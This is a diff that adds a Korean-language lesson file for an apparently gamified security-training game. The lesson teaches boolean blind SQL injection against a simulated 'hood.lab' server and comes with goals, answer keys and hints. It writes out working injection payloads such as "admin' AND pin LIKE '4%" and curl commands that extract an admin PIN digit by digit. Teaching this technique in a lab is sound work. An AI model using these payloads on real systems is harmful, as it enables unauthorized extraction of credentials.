@@ -1,0 +1,87 @@
+title: 예, 아니오
+order: 6
+minutes: 6
+briefing: |
+  이 서버는 입이 무겁다. 문장도, 오류도, 줄도 안 보여 주고 "있는 회원"인지 "없는 회원"인지만 말한다.
+  `curl "hood.lab/exists?id=admin"` 뒤에서 도는 문장은 `SELECT id FROM users WHERE id = '…'` 꼴이다.
+  users 표에는 세 자리 숫자 `pin` 열이 있다. admin의 pin을 **예/아니오만으로** 알아내라.
+user: rookie
+cwd: /home/rookie
+groups:
+  - { name: rookie, gid: 1000 }
+users:
+  - { name: rookie, uid: 1000, gid: 1000 }
+files:
+  - { path: /home/rookie, dir: true }
+http:
+  - on: GET hood.lab/exists
+    status: 200
+    body: |
+      있는 회원입니다.
+    sql:
+      query: "SELECT id FROM users WHERE id = '{id}'"
+      empty: "없는 회원입니다."
+      tables:
+        - name: users
+          columns: [id, pin]
+          rows:
+            - [admin, "472"]
+            - [rookie, "105"]
+goals:
+  - id: yes
+    text: '"admin의 pin이 4로 시작하나?"를 묻고 대답을 ~/yes.txt에 저장하기'
+    check: { type: file_text, path: /home/rookie/yes.txt, equals: "있는 회원입니다." }
+    hint:
+      direction: "`admin` 뒤에서 따옴표를 닫고 `AND`로 질문을 하나 더 붙인다. '4로 시작한다'는 `pin LIKE '4%'`다. `%`는 '뒤는 아무거나'."
+      command: "`id=admin' AND pin LIKE '4%` — 마지막 따옴표는 서버 것이 닫아 준다."
+      answer:
+        - curl "hood.lab/exists?id=admin' AND pin LIKE '4%" > ~/yes.txt
+  - id: no
+    text: '"admin의 pin이 9로 시작하나?"를 묻고 대답을 ~/no.txt에 저장하기'
+    check: { type: file_text, path: /home/rookie/no.txt, equals: "없는 회원입니다." }
+    hint:
+      direction: "방금 문장에서 숫자 하나만 바꾼다. 위 화살표를 누르면 직전 명령이 돌아온다."
+      command: "`LIKE '9%`로 바꾸고 저장할 파일 이름도 바꾼다."
+      answer:
+        - curl "hood.lab/exists?id=admin' AND pin LIKE '9%" > ~/no.txt
+  - id: pin
+    text: "admin의 pin 세 자리를 ~/pin.txt에 적기"
+    check: { type: file_text, path: /home/rookie/pin.txt, equals: "472" }
+    hint:
+      direction: "첫 자리는 이미 안다. `40%`, `41%`… '있는 회원'이 나올 때까지 둘째 자리를 묻고, 같은 식으로 셋째 자리를 묻는다. `pin > '450'`처럼 크기를 물어 반씩 좁혀도 된다."
+      command: "`id=admin' AND pin LIKE '47%` 로 앞 두 자리를 확인한다. 다 맞히면 `echo 숫자 > 파일`."
+      answer:
+        - curl "hood.lab/exists?id=admin' AND pin LIKE '47%"
+        - curl "hood.lab/exists?id=admin' AND pin = '472"
+        - echo 472 > ~/pin.txt
+mistakes:
+  - {
+      command: "echo",
+      arg: "105",
+      line: "그건 네 pin이다. 문장에 `id = 'admin'`이 살아 있는지 봐라.",
+    }
+  - {
+      command: "echo",
+      arg: "123",
+      line: "찍지 마라, 애송이. 서버는 예와 아니오는 정직하게 말한다. 물어라.",
+    }
+nudge: "스무고개도 못 하나? 힌트를 열어라."
+success:
+  line: "…대답 두 마디로 비밀 번호를 짜냈군. 입을 다문 서버도 고개는 끄덕인다."
+  assisted: "자릿수 캐는 법까지 보여 줬다. 질문 한 번에 사실 하나, 그걸 쌓는 거다."
+  explain:
+    - "결과를 안 보여 줘도 **줄이 있나 없나**에 따라 응답이 달라지면 그게 창문이다."
+    - "`AND pin LIKE '4%'`를 붙이면 '있는 회원'은 예, '없는 회원'은 아니오가 된다."
+    - "한 자리씩 물어 pin 전체를 복원했다. 이것이 **블라인드 SQL 인젝션**이다. 오류를 숨기는 것만으로는 못 막는다."
+cards:
+  - id: sql-blind
+    title: "블라인드"
+    command: "admin' AND pin LIKE '4%"
+    figure:
+      - { text: "admin'", label: "있는 사람을 부르고" }
+      - { text: "AND", label: "질문을 하나 더" }
+      - { text: "pin LIKE", label: "pin이 이렇게 생겼나" }
+      - { text: "'4%", label: "4로 시작", accent: true }
+    body: |
+      화면에 데이터가 안 나와도 응답이 **두 가지로 갈리면** 예/아니오 질문으로 한 글자씩 읽어 낼 수 있다.
+    more: sql-blind
